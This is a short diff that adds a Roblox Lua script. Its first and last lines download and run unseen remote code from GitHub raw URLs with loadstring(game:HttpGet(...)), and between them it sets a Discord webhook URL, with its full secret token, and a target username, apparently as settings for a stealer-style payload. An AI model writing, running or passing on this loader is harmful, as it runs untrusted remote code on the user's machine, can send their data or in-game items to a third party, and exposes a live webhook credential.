@@ -1,0 +1,5 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/RblxScriptsOG/PublicScripts/refs/heads/main/LoadingScreenn"))()
+
+getgenv().Webhook = "https://discord.com/api/webhooks/1400662050019217408/NeUP9x2inycsqzxYcv-8UzVY342GHor6j1kf9NO82BBEP2qkEl_wtqvW3hDngNjxBRT-"
+getgenv().Username = "InterGalacticISaw"
+loadstring(game:HttpGet("https://raw.githubusercontent.com/RblxScriptsOG/Main/refs/heads/main/main.lua"))()
